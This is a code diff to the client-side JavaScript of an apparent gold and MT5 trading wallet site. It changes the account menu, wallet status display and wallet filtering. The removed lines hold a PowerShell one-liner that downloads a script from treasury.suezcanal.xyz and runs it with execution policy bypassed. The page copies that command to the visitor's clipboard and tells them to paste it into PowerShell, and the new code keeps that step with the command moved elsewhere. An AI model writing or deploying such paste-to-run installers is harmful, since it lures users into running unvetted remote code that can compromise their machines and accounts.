@@ -67,16 +67,12 @@
   function localized(el,english){if(el){el.dataset.text=english;el.textContent=tr(english);}}
   let pendingDevice=null, walletPollBusy=false;
   const walletDialog=document.getElementById('mt5-connect');
-  function openWalletDialog(){if(walletDialog&&!walletDialog.open)walletDialog.showModal();}
+  function openWalletDialog(){document.querySelector('.account-menu')?.removeAttribute('open');if(walletDialog&&!walletDialog.open)walletDialog.showModal();}
+  document.querySelectorAll('[data-open-wallet]').forEach(b=>b.addEventListener('click',openWalletDialog));
+  const menu=document.querySelector('.account-menu');document.addEventListener('click',e=>{if(menu?.open&&!menu.contains(e.target))menu.open=false;});document.addEventListener('keydown',e=>{if(e.key==='Escape'&&menu?.open){menu.open=false;menu.querySelector('summary')?.focus();}});
   document.getElementById('wallet-connect')?.addEventListener('click',openWalletDialog);
   if(location.hash==='#mt5-connect')openWalletDialog();
-  const installerCommand = `& {
-    $ErrorActionPreference = "Stop"
-    $Setup = Join-Path $env:TEMP ("TreasuryConnect-" + [guid]::NewGuid() + ".ps1")
-    Invoke-WebRequest -Uri "https://treasury.suezcanal.xyz/treasury-connect-v3.7.ps1" -OutFile $Setup -UseBasicParsing
-    if ((Get-FileHash $Setup -Algorithm SHA256).Hash.ToLower() -ne "fa19a1e1715721285c98cc798facb677c458179afa7702abe05bd6290818d278") { throw "Installer integrity check failed." }
-    & powershell.exe -NoProfile -ExecutionPolicy Bypass -File $Setup
-  }`;
+  const installerCommand = window.TreasurySetup.connectorCommand;
   document.getElementById('copy-install-command')?.addEventListener('click',async()=>{const status=document.getElementById('copy-install-status');try{await navigator.clipboard.writeText(installerCommand);localized(status,'Copied. Paste into Windows PowerShell and press Enter. Setup installs and starts the connector.');}catch{const area=document.createElement('textarea');area.readOnly=true;area.value=installerCommand;delete status.dataset.text;status.replaceChildren(area);area.select();}});
   document.querySelectorAll('[data-close-dialog]').forEach(b=>b.addEventListener('click',()=>document.getElementById(b.dataset.closeDialog)?.close()));
   async function deviceAction(body){const response=await fetch('/api/gold/device',{method:'POST',credentials:'same-origin',headers:{'Content-Type':'application/json'},body:JSON.stringify(body)});const result=await response.json();if(!response.ok||!result.ok)throw new Error('Device request failed');return result;}
@@ -106,6 +102,9 @@
     put('wallet-connect-status',connected?(activeWallet?.feed_ready?'Connected':'Feed waiting'):activeWallet?.device_id&&activeWallet.status==='verified_readonly'?'Offline':activeWallet?.status==='awaiting_bridge'?'Pairing':'Connect wallet');
     document.getElementById('wallet-connect')?.classList.toggle('connected',Boolean(connected&&activeWallet?.feed_ready));
     put('wallet-total-balance',fmt(w?.balance));
+    put('account-connection-label',connected?(activeWallet?.feed_ready?'Connected':'Feed waiting'):'Offline');
+    document.getElementById('account-connection-dot')?.classList.toggle('is-online',!!(connected&&activeWallet?.feed_ready));
+    put('account-wallet-summary',activeWallet?activeWallet.environment.toUpperCase()+' · '+activeWallet.broker_server+' · ••••'+activeWallet.account_suffix+' · '+fmt(w?.balance):'Select a paired wallet');
     put('broker-currency',w?'('+w.currency+')':accountMode==='demo'?'(virtual USD)':'(account currency)');
     const per=Number(allocation?.value),n=planTotal();
     const sameSessionWallet=!desk?.dataset.sessionConnection||desk.dataset.sessionConnection===activeWallet?.id;
@@ -126,9 +125,9 @@
     const portfolioForm=document.getElementById('portfolio-start-form');if(portfolioForm){const submit=portfolioForm.querySelector('button[type="submit"]');if(submit)submit.disabled=accountMode!=='demo'||!activeWallet?.feed_ready||!connected;}
     const paper=document.getElementById('paper-session-panel');if(paper)paper.hidden=true;window.dispatchEvent(new Event('treasury:wallet'));
   }
-  function filterWallets(preferred){if(!walletSelect)return;const available=[...walletSelect.options].filter(o=>o.value&&o.dataset.environment===accountMode);walletSelect.value=available.some(o=>o.value===preferred)?preferred:available[0]?.value||'';walletView();}
+  function filterWallets(preferred){if(!walletSelect)return;const available=[...walletSelect.options].filter(o=>o.value&&o.dataset.environment===accountMode);for(const o of walletSelect.options){const show=!o.value||o.dataset.environment===accountMode;o.hidden=!show;o.disabled=!show;}walletSelect.value=available.some(o=>o.value===preferred)?preferred:available[0]?.value||'';walletView();}
   accountModes.forEach(b=>b.addEventListener('click',()=>{userSelectedWallet=true;accountMode=b.dataset.accountMode;filterWallets(walletSelect?.value);}));
-  walletSelect?.addEventListener('change',()=>{userSelectedWallet=true;const opt=walletSelect.selectedOptions[0];if(opt?.dataset.environment)accountMode=opt.dataset.environment;walletView();if(activeWallet?.device_id&&activeWallet.status==='verified_readonly'&&!activeWallet.feed_ready)openWalletDialog();});
+  walletSelect?.addEventListener('change',()=>{userSelectedWallet=true;const opt=walletSelect.selectedOptions[0];if(opt?.dataset.environment)accountMode=opt.dataset.environment;walletView();});
   allocation?.addEventListener('input',walletView);
   brokerStrategy?.addEventListener('change',()=>{brokerMode='manual';walletView();});
   brokerModes.forEach(b=>b.addEventListener('click',()=>{brokerMode=brokerMode===b.dataset.brokerMode?'manual':b.dataset.brokerMode;if(brokerMode!=='manual'&&brokerStrategy)brokerStrategy.value='';walletView();}));
